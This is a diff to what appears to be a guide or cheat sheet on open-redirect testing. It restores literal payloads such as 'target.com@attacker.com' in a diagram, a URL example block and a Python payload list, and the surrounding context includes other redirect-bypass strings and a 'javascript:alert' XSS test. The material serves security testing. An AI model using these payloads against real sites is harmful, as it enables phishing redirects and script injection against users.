@@ -167,7 +167,7 @@ graph TD
     E --> E1["////attacker.com"]
     E --> E2["/\/attacker.com"]
 
-    F --> F1["<EMAIL-REDACTED>"]
+    F --> F1["target.com@attacker.com"]
     F --> F2["attacker.com#target.com"]
     end
 ```
@@ -212,7 +212,7 @@ https://target.com/redirect?url=\/\/attacker.com/
 ### Special Character Abuse
 
 ```
-https://target.com/redirect?url=https://<EMAIL-REDACTED>
+https://target.com/redirect?url=https://target.com@attacker.com
 https://target.com/redirect?url=https://attacker.com#target.com
 https://target.com/redirect?url=https://attacker.com\@target.com
 ```
@@ -363,7 +363,7 @@ payloads = [
     "//attacker.com",
     "https%3A%2F%2Fattacker.com",
     "/\/attacker.com",
-    "https://<EMAIL-REDACTED>",
+    "https://target.com@attacker.com",
     "https://target.com.attacker.com",
     "javascript:alert(document.domain)"
 ]
